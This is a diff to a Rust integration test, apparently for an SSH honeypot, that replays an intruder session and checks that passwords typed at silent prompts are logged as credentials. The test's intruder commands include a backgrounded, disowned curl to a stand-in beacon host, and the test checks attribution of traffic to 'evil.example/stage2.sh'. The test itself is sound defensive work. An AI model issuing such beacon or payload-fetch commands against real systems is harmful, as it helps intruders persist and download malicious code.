@@ -254,6 +254,19 @@ async fn a_login_ends_in_a_real_debian() {
         "running",
     )
     .await;
+    // Passwords no prompt announces: only the missing echo says what they are.
+    let asks = [
+        ("read -s PW; echo got-${#PW}", "hunter2-read"),
+        (
+            "stty -echo; read PW; stty echo; echo got-${#PW}",
+            "hunter2-stty",
+        ),
+    ];
+    for (ask, answer) in asks {
+        typed(&mut channel, &mut run, ask, "got-${#PW}").await;
+        tokio::time::sleep(Duration::from_millis(500)).await;
+        typed(&mut channel, &mut run, answer, "got-12").await;
+    }
     // Something that goes on after the intruder has left.
     let late =
         "(sleep 4; curl -s -m 5 http://late.example/beacon) >/dev/null 2>&1 & disown; echo started";
@@ -297,6 +310,14 @@ async fn a_login_ends_in_a_real_debian() {
             .any(|c| str_at(c, "/rshoney/credential/secret_redacted") == "account_password"),
         "{sudo:?}"
     );
+
+    for (ask, answer) in asks {
+        command(&events, ask);
+        secret(&events, answer);
+        for e in events.iter().filter(|e| e.to_string().contains(answer)) {
+            assert_eq!(str_at(e, "/event/dataset"), "rshoney.credential", "{e}");
+        }
+    }
 
     // Whose the traffic was.
     for url in ["evil.example/stage2.sh", "203.0.113.9"] {
